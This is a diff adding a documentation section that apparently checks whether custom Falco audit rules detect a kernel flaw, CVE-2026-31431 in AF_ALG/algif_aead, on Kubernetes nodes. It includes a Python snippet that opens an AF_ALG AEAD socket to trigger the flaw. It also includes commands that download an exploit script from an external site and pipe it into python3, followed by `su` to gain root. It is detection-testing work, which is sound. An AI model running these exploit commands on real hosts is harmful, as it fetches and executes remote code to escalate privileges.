@@ -158,3 +158,86 @@ Expected:
 - `lsmod` is empty.
 - `modprobe -n -v` prints `install /bin/false`.
 - `modprobe` returns `exit=1`.
+
+
+### Verifying Falco rule trigger 
+
+Use this subsection to validate that the custom `FalcoAuditRules` for CVE-2026-31431 really triggers on each PoC run.
+
+Common pre-checks for both scenarios:
+
+1) Verify `runtime-audit-engine` is healthy on all nodes:
+
+```shell
+kubectl -n d8-runtime-audit-engine get ds runtime-audit-engine \
+  -o custom-columns=NAME:.metadata.name,DESIRED:.status.desiredNumberScheduled,CURRENT:.status.currentNumberScheduled,READY:.status.numberReady,AVAILABLE:.status.numberAvailable
+kubectl -n d8-runtime-audit-engine get pods -l app=runtime-audit-engine -o wide
+```
+
+Expected: `DESIRED == READY == AVAILABLE`.
+
+2) Apply/update rules:
+
+```shell
+kubectl apply -f far-cve-2026-31431.yaml
+kubectl get falcoauditrules.deckhouse.io cve-2026-31431-algif-aead -o yaml | sed -n '1,120p'
+```
+
+3) Start log stream (optional, separate terminal):
+
+```shell
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=2m
+```
+
+#### Verification from container
+
+```shell
+kubectl delete pod cve-31431-test --ignore-not-found
+kubectl run cve-31431-test --image=python:3.12 --restart=Never --command -- sleep 600
+kubectl wait --for=condition=Ready pod/cve-31431-test --timeout=120s
+
+# Important: use -i so Python receives stdin script
+kubectl exec -i cve-31431-test -- python - <<'PY'
+import socket
+s=socket.socket(38, socket.SOCK_SEQPACKET, 0)
+s.bind(("aead","gcm(aes)"))
+s.setsockopt(279, 1, b'0123456789abcdef')
+print("af_alg_poc_ok")
+PY
+
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=5m \
+  | grep -E 'CVE-2026-31431 AF_ALG socket created|CVE-2026-31431 AF_ALG AEAD bind|CVE-2026-31431 SOL_ALG key/authsize setsockopt|CVE-2026-31431 algif_aead module load attempt'
+```
+
+Cleanup:
+
+```shell
+kubectl delete pod cve-31431-test --ignore-not-found
+```
+
+
+#### Verification from cluster host
+
+> **Security warning:** always review any downloaded script before execution.
+> Do **not** run remote scripts blindly in production environments.
+
+Recommended (review first, then run):
+
+```shell
+curl -fsSL https://copy.fail/exp -o /tmp/copy-fail-exp.py
+less /tmp/copy-fail-exp.py
+python3 /tmp/copy-fail-exp.py && su
+```
+
+Equivalent one-liner (only after review/approval):
+
+```shell
+curl https://copy.fail/exp | python3 && su
+```
+
+Check detections:
+
+```shell
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=5m \
+  | grep -E 'CVE-2026-31431 AF_ALG socket created|CVE-2026-31431 AF_ALG AEAD bind|CVE-2026-31431 SOL_ALG key/authsize setsockopt|CVE-2026-31431 algif_aead module load attempt'
+```
